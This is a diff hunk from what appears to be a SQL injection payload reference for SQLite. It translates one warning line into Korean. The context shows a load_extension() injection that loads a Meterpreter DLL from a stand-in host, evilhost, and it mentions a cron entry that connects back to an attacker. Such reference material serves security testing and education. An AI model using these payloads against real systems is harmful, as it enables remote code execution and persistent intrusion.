@@ -113,7 +113,7 @@ This writes a new cron entry that runs every minute and connects back to the att
 
 ### Load_extension
 
-:warning: SQLite's ability to load external shared libraries (extensions) is disabled by default in most environments. When enabled, SQLite can load a compiled module using the `load_extension()` SQL function:
+:warning: 대부분의 환경에서 SQLite의 외부 공유 라이브러리(확장 모듈) 로드 기능은 기본적으로 비활성화되어 있습니다. When enabled, SQLite can load a compiled module using the `load_extension()` SQL function:
 
 ```sql
 SELECT load_extension('\\evilhost\evilshare\meterpreter.dll','DllMain');--
